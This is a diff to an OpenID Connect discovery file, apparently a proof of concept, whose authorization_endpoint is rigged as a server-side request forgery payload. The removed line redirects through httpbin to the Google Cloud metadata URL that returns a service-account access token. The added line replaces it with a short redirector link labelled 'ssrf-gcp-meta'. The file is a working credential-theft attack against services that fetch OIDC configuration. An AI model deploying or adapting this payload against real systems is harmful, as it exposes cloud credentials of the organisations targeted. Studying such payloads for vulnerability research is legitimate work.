@@ -1,6 +1,6 @@
 {
   "issuer": "https://ph5i.github.io/oidc-poc-1796848647",
-  "authorization_endpoint": "https://httpbin.org/redirect-to?url=http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token&status_code=302",
+  "authorization_endpoint": "https://p.0xy.us/r/ssrf-gcp-meta",
   "token_endpoint": "https://ph5i.github.io/oidc-poc-1796848647/token",
   "userinfo_endpoint": "https://ph5i.github.io/oidc-poc-1796848647/userinfo",
   "jwks_uri": "https://ph5i.github.io/oidc-poc-1796848647/.well-known/jwks.json",
